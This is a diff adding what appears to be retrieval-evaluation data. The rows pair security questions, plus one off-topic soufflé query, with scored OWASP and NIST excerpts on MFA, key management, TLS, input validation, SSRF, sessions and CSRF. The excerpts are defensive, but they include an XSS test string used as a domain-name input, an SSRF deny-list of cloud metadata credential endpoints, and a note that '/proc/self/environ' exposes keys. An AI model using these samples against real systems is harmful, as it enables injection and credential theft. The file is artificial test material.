+#### Pros
+
+- None that are not also present in passwords.
+
+#### Cons
+
+- No longer recognized as an acceptable authentication factor.
+- Questions often have easily guessable answers.
+- Answers to questions can often be obtained from social media or other sources.
+- Questions must be carefully chosen so that users will remember answers years later.
+- Susceptible to phishing.
+
+## Something You Have
+
+Possession-based authentication is based on the user having a physical or digital item that is required to authenticate. This is the most common form of MFA, and is often used in conjunction with passwords. The most common types of possession-based authentication are hardware and software tokens, and digital certificates. If properly implemented then this can be significantly more difficult for a remote attacker to compromise; however it also creates an additional administrative burden on the user, as they must keep the authentication factor with them whenever they wish to use it.
+
+### One-Time Password Tokens
+
+One-Time Password (OTP) tokens are a form of possession-based authentication, where the user is required to submit a constantly changing numeric code in order to authenticate. The most common of which is Time-based One-Time Password (TOTP) tokens, which can be both hardware and software based.
+
+#### Hardware OTP Tokens
+
+Hardware OTP Tokens generate a constantly changing numeric codes, which must be submitted when authenticating. Most well-known of these is the [RSA SecureID](https://en.wikipedia.org/wiki/RSA_SecurID), which generates a six digit number that changes every 60 seconds.
+
+##### Pros
+
+- As the tokens are separate physical devices, they are almost impossible for an attacker to compromise remotely.
+- Tokens can be used without requiring the user to have a mobile phone or other device.
+
+##### Cons
+
+- Deploying physical tokens to users is expensive and complicated.
+- If a user loses their token it could take a significant amount of time to purchase and ship them a new one.
+- Some implementations require a backend server, which can introduce new vulnerabilities as well as a single point of failure.
+- Stolen tokens can be used without a PIN or device unlock code.
+- Susceptible to phishing (although short-lived).
+
+#### Software OTP Tokens
+
+A cheaper and easier alternative to hardware tokens is using software to generate Time-based One-Time Password (TOTP) codes. This would typically involve the user installing a TOTP application on their mobile phone, and then scanning a QR code provided by the web application which provides the initial seed. The authenticator app generates a numeric code using a configured time step; [RFC 6238 recommends a default of 30 seconds](https://www.rfc-editor.org/rfc/rfc6238.html#section-5.2). The app and"
+What is the core idea behind zero trust architecture?,1,nist_sp800_207_zero_trust.txt:1,0.596561,Zero Trust Architecture (SP 800-207),https://csrc.nist.gov/pubs/sp/800/207/final,"Resource-focused access decisions
+
+Zero trust architecture focuses on protecting resources such as services and data. Network location and ownership alone do not establish trust. An organization evaluates the identity of the requester and the device before establishing access to an enterprise resource.
+
+Use policy decisions that consider available context such as asset posture and identity, and grant access for the requested resource under the applicable policy. The same principles apply when resources and users are distributed across remote sites and cloud services. An internal network address is insufficient proof of permission."
+What is the core idea behind zero trust architecture?,2,owasp_key_management.txt:9,0.394697,OWASP Key Management Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Key_Management_Cheat_Sheet.html,"1. Limiting the amount of time a symmetric or private key is in plaintext form.
+2. Preventing humans from viewing plaintext symmetric and private keys.
+3. Restricting plaintext symmetric and private keys to physically protected containers. This includes key generators, key-transport devices, key loaders, cryptographic modules, and key-storage devices.
+4. Using integrity checks to ensure that the integrity of a key or its association with other data has not been compromised. For example, keys may be wrapped (i.e., encrypted) in such a manner that unauthorized modifications to the wrapping or to the associations will be detected.
+5. Employing key confirmation (see NIST SP 800-57 Part 1 Section 4.2.5.5) to help ensure that the proper key was, in fact, established.
+6. Establishing an accountability system that keeps track of each access to symmetric and private keys in plaintext form.
+7. Providing a cryptographic integrity check on the key (e.g., using a MAC or a digital signature).
+8. The use of trusted timestamps for signed data. i. Destroying keys as soon as they are no longer needed.
+9. Creating a compromise-recovery plan, especially in the case of a CA compromise.
+
+A compromise-recovery plan is essential for restoring cryptographic security services in the event of a key compromise. A compromise-recovery plan shall be documented and easily accessible.
+
+The compromise-recovery plan should contain:
+
+1. The identification and contact info of the personnel to notify.
+2. The identification and contact info of the personnel to perform the recovery actions.
+3. The re-key method.
+4. An inventory of all cryptographic keys and their use (e.g., the location of all certificates in a system).
+5. The education of all appropriate personnel on the recovery procedures.
+6. An identification and contact info of all personnel needed to support the recovery procedures.
+7. Policies that key-revocation checking be enforced (to minimize the effect of a compromise).
+8. The monitoring of the re-keying operations (to ensure that all required operations are performed for all affected keys).
+9. Any other recovery procedures, which may include:
+    1. Physical inspection of the equipment.
+    2. Identification of all information that may be compromised as a result of the incident.
+    3. Identification of all signatures that may be invalid, due to the compromise of a signing key.
+    4. Distribution of new keying material, if required.
+
+### Zeroization and Destruction
+
+Destruction is the final state in the cryptographic key lifecycle. Key management policies should account for the lifecycle key states described in [NIST SP 800-57 Part 1 Rev. 5](https://csrc.nist.gov/pubs/sp/800/57/pt1/r5/final) Section 7 (such as pre-activation, active, suspended, deactivated, compromised, and destroyed).
+
+Revoke compromised keys promptly and stop using them to protect new data. Retain only tightly controlled access needed for recovery or migration of previously protected data. Destroy all copies of secret and private keys, including backup, archived, escrowed, and memory copies, as soon as they are no longer needed for decryption or recovery and retention requirements are satisfied. Public verification keys may be retained to verify archived signatures ([NIST SP 800-57 Part 1 Rev. 5](https://csrc.nist.gov/pubs/sp/800/57/pt1/r5/final) Sections"
+What is the core idea behind zero trust architecture?,3,owasp_transport_layer_security.txt:8,0.362412,OWASP Transport Layer Security Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Transport_Layer_Security_Cheat_Sheet.html,"can read application data sent to that endpoint, even when the client uses a certificate. Validate the server's identity and trust configuration independently; see [Public Key Pinning](#public-key-pinning) for applications that need to restrict server trust further.
+
+Challenges and Considerations
+
+Client certificates are rarely used in public systems due to several challenges:
+
+- Issuing and managing client certificates involves significant administrative overhead.
+- Non-technical users may find installing client certificates difficult.
+- Organizations' TLS decryption practices can cause client certificate authentication, a key component of mTLS, to fail.
+
+Despite these challenges, client certificates and mTLS should be considered for high-value applications or APIs, particularly where users are technically sophisticated or part of the same organization.
+
+### Public Key Pinning
+
+Public key pinning can be used to provides assurance that the server's certificate is not only valid and trusted, but also that it matches the certificate expected for the server. This provides protection against an attacker who is able to obtain a valid certificate, either by exploiting a weakness in the validation process, compromising a trusted certificate authority, or having administrative access to the client.
+
+Public key pinning was added to browsers in the HTTP Public Key Pinning (HPKP) standard. However, due to a number of issues, it has subsequently been deprecated and is no longer recommended or [supported by modern browsers](https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Public-Key-Pins).
+
+However, public key pinning can still provide security benefits for mobile applications, thick clients and server-to-server communication. This is discussed in further detail in the [Pinning Cheat Sheet](Pinning_Cheat_Sheet.md).
+
+## References
+
+- [TLS Reference: Server-Side TLS](https://docs.tlsref.org/server-side-tls.html)
+- [SP 800-52 Rev. 2 Guidelines for the Selection, Configuration, and Use of Transport Layer Security (TLS) Implementations](https://nvlpubs.nist.gov/nistpubs/SpecialPublications/NIST.SP.800-52r2.pdf)"
+"Why should applications validate input on the server, and what does validation not replace?",1,owasp_input_validation.txt:1,0.515307,OWASP Input Validation Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Input_Validation_Cheat_Sheet.html,"# Input Validation Cheat Sheet
+
+## Introduction
+
+Input validation checks whether data meets an application's requirements before the application uses it. It reduces the risk of malformed data, invalid business operations, and excessive resource consumption. [OWASP's Proactive Control C3](https://top10proactive.owasp.org/archive/2024/the-top-10/c3-validate-input-and-handle-exceptions/) distinguishes validation from the additional defenses needed when using that data:
+
+- Use [parameterized queries](SQL_Injection_Prevention_Cheat_Sheet.md) for SQL and [context-aware output encoding](Cross_Site_Scripting_Prevention_Cheat_Sheet.md#output-encoding) to prevent cross-site scripting (XSS).
+- Check [authorization](Authorization_Cheat_Sheet.md) separately: a valid account identifier does not mean the caller may access that account.
+
+## Input Validation Strategies
+
+Validate both **syntax** (the expected type and format) and **semantics** (whether the value makes sense for the operation). For example, a booking needs valid dates and an end date after its start date. [CWE-20](https://cwe.mitre.org/data/definitions/20.html) describes these checks, including consistency between related fields.
+
+Define rules for each field:
+
+| Input | Rules to enforce |
+| --- | --- |
+| Fixed choices | Exact membership in the allowed set, including values submitted from drop-down menus |
+| Numbers and dates | Expected type, accepted format, and minimum and maximum values |
+| Strings | Length limits and the characters or structure required by the field |
+| Objects | Allowed fields, required fields, and rules for missing or null values |
+| Arrays | Minimum and maximum item counts and validation of every item, including nested objects |
+
+### Allowlist vs Denylist
+
+Define what the application accepts and reject values outside those rules. Do not try to recognize every malicious string. Blocking apostrophes, for example, rejects legitimate names without making a database query safe. For free-form comments, an allowlist can permit broad Unicode text while limiting its length; it need not restrict users to letters and digits.
+
+## Implementing Input Validation
+
+### Parse Safely, Then Validate
+
+Apply request size limits before buffering or parsing input, and configure parser limits such as maximum nesting depth. JSON explicitly supports [implementation limits on size, depth, and numbers](https://www.rfc-editor.org/info/rfc8259/#section-9). A schema check after parsing cannot protect a parser that has already exhausted resources.
+
+Use a maintained parser for the expected format, handle parsing failures, and validate the resulting values before business processing or storage. Configure parsers for untrusted input; see [XML External Entity Prevention](XML_External_Entity_Prevention_Cheat_Sheet.md#general-guidance) and [Deserialization](Deserialization_Cheat_Sheet.md). Converting text to an integer only establishes a type: it does not establish an acceptable quantity.
+
+Decode according to the protocol before checking field rules. Validate the representation that will actually be used, and avoid decoding it again downstream; [CWE-20](https://cwe.mitre.org/data/definitions/20.html) explains how inconsistent decoding can invalidate earlier checks.
+
+### Validate Structured Data
+
+Use your framework's validators or a schema validator to enforce field rules. For JSON, explicitly configure [required and additional properties](https://json-schema.org/understanding-json-schema/reference/object); listing a property alone neither requires it nor rejects unknown fields. Apply schemas to nested objects and use [item schemas and array length limits](https://json-schema.org/understanding-json-schema/reference/array). Keep business checks, such as date ordering, alongside these structural checks.
+
+Reject invalid requests with a clear error; do not continue with partially validated data. Bind only intended input fields to application objects; see [Mass Assignment](Mass_Assignment_Cheat_Sheet.md).
+
+###"
+"Why should applications validate input on the server, and what does validation not replace?",2,owasp_server_side_request_forgery_prevention.txt:8,0.446662,OWASP Server Side Request Forgery Prevention Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html,"a validated address as described under [domain name validation](#domain-name); checking DNS answers separately does not prevent DNS rebinding.
+3. The application will receive the protocol to use for the request via a dedicated input parameter for which it will verify the value against an allowed list of protocols (`HTTP` or `HTTPS`).
+4. The application will receive the parameter name for the token to pass to the *TargetedApplication* via a dedicated input parameter for which it will only allow the characters set `[a-z]{1,10}`.
+5. The application will receive the token itself via a dedicated input parameter for which it will only allow the characters set `[a-zA-Z0-9]{20}`.
+6. The application will receive and validate (from a security point of view) any business data needed to perform a valid call.
+7. The application will build the HTTP POST request **using only validated information** and connect only to an IP address validated in step 2 (*don't forget to disable the support for [redirection](https://developer.mozilla.org/en-US/docs/Web/HTTP/Redirections) in the web client used*).
+
+##### Network layer
+
+Similar to the following [section](Server_Side_Request_Forgery_Prevention_Cheat_Sheet.md#network-layer).
+
+## IMDSv2 in AWS
+
+In cloud environments SSRF is often used to access and steal credentials and access tokens from metadata services (e.g. AWS Instance Metadata Service, Azure Instance Metadata Service, GCP metadata server).
+
+[IMDSv2](https://aws.amazon.com/blogs/security/defense-in-depth-open-firewalls-reverse-proxies-ssrf-vulnerabilities-ec2-instance-metadata-service/) is an additional defense-in-depth mechanism for AWS that mitigates some of the instances of SSRF.
+
+To leverage this protection migrate to IMDSv2 and disable old IMDSv1. Check out [AWS documentation](https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/instancedata-data-retrieval.html) for more details.
+
+## Deny-list (Last Resort)
+
+**Deny-lists are bypass-prone. Prefer allow-lists.**
+
+**When unavoidable, block these minimum ranges:**
+
+| Service | Block IPs/Domains |
+|---------|-------------------|
+| **AWS IMDS** | `169.254.169.254`, `fd00:ec2::254` ([IPv6 endpoint](https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/instancedata-data-retrieval.html#instancedata-inside-access)) |
+| **GCP Metadata** | `metadata.google.internal`, `169.254.169.254` |
+| **Azure IMDS** | `169.254.169.254` |
+| **Localhost** | `127.0.0.0/8`, `0.0.0.0/8`, `::1/128` |
+| **RFC1918 Private** | `10.0.0.0/8`, `172.16.0.0/12`, `192.168.0.0/16` |
+| **IPv4 Link-Local** | `169.254.0.0/16` ([RFC 3927](https://datatracker.ietf.org/doc/html/rfc3927#section-1)), which also covers the AWS credential endpoints for [ECS tasks](https://docs.aws.amazon.com/AmazonECS/latest/developerguide/task-iam-roles.html#task-iam-role-considerations) (`169.254.170.2`) and [EKS Pod Identity](https://docs.aws.amazon.com/eks/latest/userguide/pod-id-how-it-works.html#pod-id-agent-pod) (`169.254.170.23`) |
+| **IPv6 Unique Local** | `fc00::/7` ([RFC 4193](https://datatracker.ietf.org/doc/html/rfc4193#section-3.1)) |
+| **IPv6 Link-Local** | `fe80::/10` ([RFC 4291](https://datatracker.ietf.org/doc/html/rfc4291#section-2.5.6)) |
+| **Multicast** | `224.0.0.0/4`, `ff00::/8` |
+| **IPv4-mapped IPv6** | `::ffff:0:0/96` ([IANA](https://www.iana.org/assignments/iana-ipv6-special-registry/iana-ipv6-special-registry.xhtml)) |
+| **NAT64** | `64:ff9b::/96`, `64:ff9b:1::/48` ([IANA](https://www.iana.org/assignments/iana-ipv6-special-registry/iana-ipv6-special-registry.xhtml)) |
+
+**Normalize before you compare.** Unmap or canonicalize an address to its native IPv4 form *before* checking it against these ranges. An IPv4-mapped address (`::ffff:169.254.169.254`) reaches the same host as its IPv4 form. A NAT64 address (`64:ff9b::a9fe:a9fe`) does too on networks that run a NAT64 gateway. Both slip past a check that only matches IPv4-shaped strings or compares against IPv4 CIDRs, so a blocked address such as the cloud metadata IP stays reachable.
+
+**Full production example:** [ComputerCraft SSRF deny-list](https://github.com/cc-tweaked/CC-Tweaked/blob/b9ed66983d714bcb5c6bf15b428e01a035106dbf/projects/core/src/main/java/dan200/computercraft/core/apis/http/options/AddressPredicate.java#L112-L157)
+
+**Sources:**
+
+- [IANA IPv4 Special Registry](https://www.iana.org/assignments/iana-ipv4-special-registry/iana-ipv4-special-registry.xhtml)
+- [IANA IPv6 Special Registry](https://www.iana.org/assignments/iana-ipv6-special-registry/iana-ipv6-special-registry.xhtml)
+
+## Semgrep Rules
+
+[Semgrep](https://semgrep.dev/) is a command-line tool for offline static analysis. Use pre-built or custom rules to enforce code and security standards in your codebase.
+Explore the [Semgrep rules](https://semgrep.dev/r?q=ssrf) for SSRF to effectively identify and investigate potential SSRF vulnerabilities.
+
+## Tools and code used for schemas
+
+- [Mermaid Online Editor](https://mermaidjs.github.io/mermaid-live-editor)"
+"Why should applications validate input on the server, and what does validation not replace?",3,owasp_server_side_request_forgery_prevention.txt:4,0.432151,OWASP Server Side Request Forgery Prevention Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html,"the first layer of validation can be applied using libraries that ensure the security of the domain name format, based on the technology used (library option is proposed here in order to delegate the managing of the domain name format and leverage battle tested validation function):
+
+> Verification of the proposed libraries has been performed to ensure that the proposed functions do not perform any DNS resolution query.
+
+- **JAVA:** Method [DomainValidator.isValid](https://commons.apache.org/proper/commons-validator/apidocs/org/apache/commons/validator/routines/DomainValidator.html#isValid(java.lang.String)) from the [Apache Commons Validator](http://commons.apache.org/proper/commons-validator/) library.
+- **.NET**: Method [Uri.CheckHostName](https://docs.microsoft.com/en-us/dotnet/api/system.uri.checkhostname?view=netframework-4.8) from the SDK.
+- **JavaScript**: Library [is-valid-domain](https://www.npmjs.com/package/is-valid-domain).
+- **Python**: Module [validators.domain](https://validators.readthedocs.io/en/latest/#module-validators.domain).
+- **Ruby**: No valid dedicated gem has been found.
+    - [domainator](https://github.com/mhuggins/domainator), [public_suffix](https://github.com/weppos/publicsuffix-ruby) and [addressable](https://github.com/sporkmonger/addressable) has been tested but unfortunately they all consider `<script>alert(1)</script>.owasp.org` as a valid domain name.
+    - This regex, taken from [here](https://stackoverflow.com/a/26987741), can be used: `^(((?!-))(xn--|_{1,1})?[a-z0-9-]{0,61}[a-z0-9]{1,1}\.)*(xn--)?([a-z0-9][a-z0-9\-]{0,60}|[a-z0-9-]{1,30}\.[a-z]{2,})$`
+
+Example of execution of the proposed regex for Ruby:
+
+```ruby
+domain_names = [""owasp.org"",""owasp-test.org"",""doc-test.owasp.org"",""doc.owasp.org"",
+                ""<script>alert(1)</script>"",""<script>alert(1)</script>.owasp.org""]
+domain_names.each { |domain_name|
+    if ( domain_name =~ /^(((?!-))(xn--|_{1,1})?[a-z0-9-]{0,61}[a-z0-9]{1,1}\.)*(xn--)?([a-z0-9][a-z0-9\-]{0,60}|[a-z0-9-]{1,30}\.[a-z]{2,})$/ )
+        puts ""[i] #{domain_name} is VALID""
+    else
+        puts ""[!] #{domain_name} is INVALID""
+    end
+}
+```
+
+```bash
+$ ruby test.rb
+[i] owasp.org is VALID
+[i] owasp-test.org is VALID
+[i] doc-test.owasp.org is VALID
+[i] doc.owasp.org is VALID
+[!] <script>alert(1)</script> is INVALID
+[!] <script>alert(1)</script>.owasp.org is INVALID
+```
+
+After ensuring the validity of the incoming domain name, the second layer of validation is applied:
+
+1. Build an allowlist with all the domain names of every identified and trusted applications.
+2. Verify that the domain name received is part of this allowlist (string strict comparison with case sensitive).
+
+Domain allowlisting alone does not prevent DNS rebinding. Validate the resolved destination IP addresses against the application's permitted networks, then ensure the HTTP client connects only to validated addresses. A second, unchecked DNS lookup between validation and connection can bypass these checks; see [GitLab's URL blocker guidance](https://docs.gitlab.com/development/secure_coding_guidelines/ruby/#url-blocker--validation-libraries).
+
+Use an HTTP client mechanism that connects to the validated IP while preserving the original hostname for the HTTP `Host` header, TLS Server Name Indication (SNI), and certificate verification, as illustrated by [curl's custom address resolution](https://everything.curl.dev/usingcurl/connections/name.html#provide-a-custom-ip-address-for-a-name). Apply the destination policy to retries and fallback connections as well. The following DNS configuration and monitoring provide additional detection, not a substitute for connection-time enforcement:
+
+1. Ensure that the domains that are part of your organization are resolved by your internal DNS server first in the chains of DNS resolvers.
+2. Monitor the domains allowlist in order to detect when any of them resolves to a/an:
+   - Local IP address (V4 + V6).
+   - Internal IP of your organization (expected to be in private IP ranges) for the domain that are not part of your organization.
+
+The following Python3 script can be used, as a starting point, for the monitoring mentioned above:
+
+```python
+# Dependencies: pip install ipaddress dnspython
+import ipaddress
+import dns.resolver
+
+# Configure the allowlist to check
+DOMAINS_ALLOWLIST = [""owasp.org"", ""labslinux""]
+
+# Configure the DNS resolver to use for all DNS queries
+DNS_RESOLVER = dns.resolver.Resolver()
+DNS_RESOLVER.nameservers = [""1.1.1.1""]
+
+def verify_dns_records(domain, records, type):
+    """"""
+    Verify if one of the DNS records resolve to a non public IP address.
+    Return"
+What is the best way to make a chocolate soufflé rise evenly?,1,owasp_session_management.txt:5,0.097952,OWASP Session Management Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Session_Management_Cheat_Sheet.html,"hash using a constant-time comparison. Never accept the identifier alone as proof of authentication. Use a consistent verifier representation when creating and validating the session. A fast hash is sufficient for these random verifiers; password hashing algorithms are unnecessary.
+
+Generate the token, or the secret verifier in the split design, using a CSPRNG with at least 128 bits of entropy; prefer 160 bits or more, following [OAuth's guidance for generated credentials](https://www.rfc-editor.org/rfc/rfc6749.html#section-10.10). Generate the verifier independently of the identifier; the public identifier does not count toward the verifier's entropy.
+
+One-way storage protects against read-only disclosure of session records and backups that contain only verifier hashes. It does not protect against stolen cookies, modification of session records, or compromise of the application. Do not persist the raw verifier alongside its hash.
+
+In either design, restrict access to the session store and encrypt backups and replicas at rest. Follow the [session logging protections](#logging-sessions-life-cycle-monitoring-creation-usage-and-destruction-of-session-ids) and [session renewal guidance](#renew-the-session-id-after-any-privilege-level-change).
+
+### Used vs. Accepted Session ID Exchange Mechanisms
+
+A web application should make use of cookies for session ID exchange management. If a user submits a session ID through a different exchange mechanism, such as a URL parameter, the web application should avoid accepting it as part of a defensive strategy to stop session fixation.
+
+**NOTE**:
+
+- Even if a web application makes use of cookies as its default session ID exchange mechanism, it might accept other exchange mechanisms too.
+- It is therefore required to confirm via thorough testing all the different mechanisms currently accepted by the web application when processing and managing session IDs, and limit the accepted session ID tracking mechanisms to just cookies.
+- In the past, some web applications used URL parameters, or even switched from cookies to URL parameters (via automatic URL rewriting), if certain conditions are met (for example, the identification of web clients without support for cookies or not accepting cookies due to user privacy concerns).
+
+### Transport Layer Security
+
+In order to protect the session ID exchange from active eavesdropping and passive disclosure in the network traffic, it is essential to use an encrypted HTTPS (TLS) connection for the entire web session, not only for the authentication process where the user credentials are exchanged. This may be mitigated by [HTTP Strict Transport Security (HSTS)](HTTP_Strict_Transport_Security_Cheat_Sheet.md) for a client that supports it.
+
+Additionally, the `Secure` [cookie attribute](https://developer.mozilla.org/en-US/docs/Web/HTTP/Cookies#Secure_and_HttpOnly_cookies) must be used to ensure the session ID is only exchanged through an encrypted channel. The usage of an encrypted communication channel also protects the session against some session fixation attacks where the attacker is able to intercept and manipulate the web traffic to inject (or fix) the session ID on the victim's web browser.
+
+The following set of best practices are focused on protecting the session ID (specifically when cookies are used) and helping with the integration of HTTPS within the web application:
+
+- Do not switch a given session from HTTP to HTTPS, or vice-versa, as this will disclose the session ID in the clear through the network.
+    - When"
+What is the best way to make a chocolate soufflé rise evenly?,2,owasp_cryptographic_storage.txt:5,0.092229,OWASP Cryptographic Storage Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Cryptographic_Storage_Cheat_Sheet.html,"should be handled:
+
+1. Decrypting it and re-encrypting it with the new key.
+2. Marking each item with the ID of the key that was used to encrypt it, and storing multiple keys to allow the old data to be decrypted.
+
+The first option should generally be preferred, as it greatly simplifies both the application code and key management processes; however, it may not always be feasible. Note that old keys should generally be stored for a certain period after they have been retired, in case old backups of copies of the data need to be decrypted.
+
+It is important that the code and processes required to rotate a key are in place **before** they are required, so that keys can be quickly rotated in the event of a compromise. Additionally, processes should also be implemented to allow the encryption algorithm or library to be changed, in case a new vulnerability is found in the algorithm or implementation.
+
+## Key Storage
+
+Securely storing cryptographic keys is one of the hardest problems to solve, as the application always needs to have some level of access to the keys in order to decrypt the data. While it may not be possible to fully protect the keys from an attacker who has fully compromised the application, a number of steps can be taken to make it harder for them to obtain the keys.
+
+Where available, the secure storage mechanisms provided by the operating system, framework or cloud service provider should be used. These include:
+
+- A physical Hardware Security Module (HSM).
+- A virtual HSM.
+- Key vaults such as [Amazon KMS](https://aws.amazon.com/kms/) or [Azure Key Vault](https://azure.microsoft.com/en-gb/services/key-vault/).
+- An external secrets management service such as [Conjur](https://github.com/cyberark/conjur) or [HashiCorp Vault](https://github.com/hashicorp/vault).
+- Secure storage APIs provided by the [ProtectedData](https://docs.microsoft.com/en-us/dotnet/api/system.security.cryptography.protecteddata?redirectedfrom=MSDN&view=netframework-4.8) class in the .NET framework.
+
+There are many advantages to using these types of secure storage over simply putting keys in configuration files. The specifics of these will vary depending on the solution used, but they include:
+
+- Central management of keys, especially in containerised environments.
+- Easy key rotation and replacement.
+- Secure key generation.
+- Simplifying compliance with regulatory standards such as FIPS 140 or PCI DSS.
+- Making it harder for an attacker to export or steal keys.
+
+In some cases none of these will be available, such as in a shared hosting environment, meaning that it is not possible to obtain a high degree of protection for any encryption keys. However, the following basic rules can still be followed:
+
+- Do not hard-code keys into the application source code.
+- Do not check keys into version control systems.
+- Protect the configuration files containing the keys with restrictive permissions.
+- Avoid storing keys in environment variables, as these can be accidentally exposed through functions such as [phpinfo()](https://www.php.net/manual/en/function.phpinfo.php) or through the `/proc/self/environ` file.
+
+The [Secrets Management Cheat Sheet](Secrets_Management_Cheat_Sheet.md) provides more details on securely storing secrets.
+
+### Separation of Keys and Data
+
+Where possible, encryption keys should be stored in a separate location from encrypted"
+What is the best way to make a chocolate soufflé rise evenly?,3,owasp_csrf_prevention.txt:12,0.088689,OWASP Cross-Site Request Forgery Prevention Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html,"can provide a reasonable CSRF defense, provided every one of the following holds:
+
+- The application does not share a registrable domain with any host, subdomain, or service you do not fully control.
+- No `GET` (or other safe-method) endpoint in the application performs a state-changing action. All state changes require `POST`, `PUT`, `PATCH`, or `DELETE`.
+- The session cookie is set with `SameSite=Strict`, or `SameSite=Lax` combined with the `__Host-` prefix and a strict audit of every `GET` handler.
+- Origin or Referer verification (see below) is in place for defense in depth on state-changing endpoints.
+- You are comfortable excluding users whose browsers do not enforce `SameSite`, or you accept the residual risk that those users face.
+
+For any application that does not meet all of the above, `SameSite` should be treated as a defense-in-depth layer and combined with a CSRF token or a double-submit pattern rather than relied on alone.
+
+### Using Standard Headers to Verify Origin
+
+There are two steps to this mitigation method, both of which examine an HTTP request header value:
+
+1. Determine the origin that the request is coming from (source origin). Can be done via Origin or Referer headers.
+2. Determining the origin that the request is going to (target origin).
+
+At server-side, we verify if both of them match. If they do, we accept the request as legitimate (meaning it's the same origin request) and if they don't, we discard the request (meaning that the request originated from cross-domain). Reliability on these headers comes from the fact that they cannot be altered programmatically as they fall under [forbidden headers](https://developer.mozilla.org/en-US/docs/Glossary/Forbidden_header_name) list, meaning that only the browser can set them.
+
+#### Identifying Source Origin (via Origin/Referer Header)
+
+##### Checking the Origin Header
+
+If the Origin header is present, verify that its value matches the target origin. HTTPS alone does not guarantee that the header is present; the [Fetch Standard conditions its inclusion on the request context and method](https://fetch.spec.whatwg.org/#append-a-request-origin-header).
+
+##### Checking the Referer Header if Origin Header Is Not Present
+
+If the Origin header is not present, verify that the hostname in the Referer header matches the target origin. This method of CSRF mitigation is also commonly used with unauthenticated requests, such as requests made prior to establishing a session state, which is required to keep track of a synchronization token.
+
+In both cases, make sure the target origin check is strong. For example, if your site is `example.org` make sure `example.org.attacker.com` does not pass your origin check (i.e, match through the trailing / after the origin to make sure you are matching against the entire origin).
+
+If neither header establishes a trusted source origin, reject the protected state-changing request unless another configured CSRF defense, such as a valid CSRF token, succeeds. Missing headers and `Origin: null` are not evidence of a same-origin request.
+
+#### Identifying the Target Origin
+
+Generally, it's not always easy to determine the target origin. You are not always able to simply grab the target origin (i.e., its hostname and port"
